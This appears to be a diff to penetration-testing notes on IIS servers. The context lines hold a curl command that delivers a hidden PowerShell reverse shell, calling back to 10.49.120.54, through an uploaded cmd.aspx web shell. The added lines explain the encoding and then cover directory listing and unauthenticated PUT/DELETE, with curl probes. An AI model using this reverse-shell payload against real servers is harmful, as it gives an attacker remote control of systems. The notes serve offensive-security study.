@@ -173,3 +173,25 @@ $client.Close()""
   curl -G "http://10.49.157.160/webdav/cmd.aspx" \
 >   --data-urlencode 'cmd=powershell -NoP -NonI -W Hidden -Exec Bypass -c "$client = New-Object System.Net.Sockets.TCPClient('"'"'10.49.120.54'"'"',443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes,0,$bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + '"'"'PS '"'"' + (pwd).Path + '"'"'> '"'"';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"'  
 ```
+- URL-encode the entire command and pass it as the **cmd** parameter to **cmd.aspx**
+
+
+
+# IIS Misconfigurations
+
+## Misconfigurations 1: Directory Listing Enabled
+- What it is?
+    - When IIS has no default document configured for a directory(no index.html, no default.aspx), and directory browsing feature is enabled, IIS renders file listing instead of returning 403 forbidden error. This is commonly called directory listing
+
+- Why it matters?
+    - It directly exposes content of web directories
+    - Backup files, configuration exports, uploaded user content, and source code backups become visible and downloadable without any authentication
+
+```
+curl http://machine_ip/uploads/
+```
+
+## Misconfiguration 2: HTTP PUT and DELETE without Authentication
+```
+curl -X OPTIONS http://machine_ip/ -sv 2>&1 | grep "Allow:"
+```
